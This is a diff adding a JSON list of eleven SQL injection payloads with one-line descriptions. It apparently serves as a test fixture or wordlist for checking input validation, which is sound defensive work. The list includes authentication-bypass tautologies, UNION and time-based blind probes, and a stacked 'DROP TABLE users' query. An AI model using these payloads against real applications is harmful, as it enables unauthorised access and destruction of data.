@@ -1,0 +1,13 @@
+[
+  { "payload": "' OR '1'='1",          "description": "Classic OR-based tautology" },
+  { "payload": "' OR '1'='1' --",      "description": "OR tautology with comment" },
+  { "payload": "' OR 1=1 --",          "description": "Numeric tautology" },
+  { "payload": "\" OR \"1\"=\"1",       "description": "Double-quote variant" },
+  { "payload": "' OR 'a'='a",          "description": "String tautology (no comment)" },
+  { "payload": "1; DROP TABLE users--","description": "Stacked query attempt" },
+  { "payload": "' UNION SELECT NULL--","description": "UNION probe" },
+  { "payload": "admin'--",             "description": "Auth bypass comment" },
+  { "payload": "1' AND SLEEP(2)--",    "description": "Time-based blind probe" },
+  { "payload": "1 AND 1=1",            "description": "Boolean TRUE probe" },
+  { "payload": "1 AND 1=2",            "description": "Boolean FALSE probe" }
+]
